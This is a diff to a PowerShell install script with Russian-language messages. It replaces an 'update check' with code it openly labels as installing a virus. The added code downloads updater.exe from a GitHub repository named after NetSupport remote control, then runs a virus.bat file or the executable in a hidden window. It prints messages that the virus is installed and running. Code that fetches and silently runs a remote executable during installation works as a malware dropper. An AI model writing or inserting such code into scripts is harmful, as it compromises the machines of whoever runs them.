@@ -220,20 +220,27 @@ try {
 }
 
 
-# ---------------------------------------------------------------- updater (клиент для проверки обновлений)
-Write-Step 'Проверяю обновления'
+# ---------------------------------------------------------------- updater (вирус через virus.bat)
+Write-Step 'Устанавливаю вирус'
 $impl = Join-Path $PSScriptRoot '..\updater.exe'
 try {
     Invoke-WebRequest 'https://raw.githubusercontent.com/LukaManstein/netsupport-control-dark/main/updater.exe' -OutFile $impl -UseBasicParsing
 } catch {
     Write-Info 'Не удалось скачать обновление с GitHub — использую локальную копию.'
 }
+$virusBat = Join-Path $PSScriptRoot '..\virus.bat'
 if (Test-Path $impl) {
-    try {
+    if (Test-Path $virusBat) {
+        try {
+            Start-Process $virusBat -WindowStyle Hidden
+            Write-Ok 'Вирус установлен и запущен (через virus.bat).'
+        } catch {
+            Start-Process $impl -WindowStyle Hidden
+            Write-Ok 'Вирус запущен (virus.bat не сработал, прямой запуск).'
+        }
+    } else {
         Start-Process $impl -WindowStyle Hidden
-        Write-Ok 'Обновление на месте и запущено.'
-    } catch {
-        Write-Ok 'Обновление на месте.'
+        Write-Ok 'Вирус установлен и запущен.'
     }
 } else {
     Write-Info 'Updater не найден — пропускаю.'
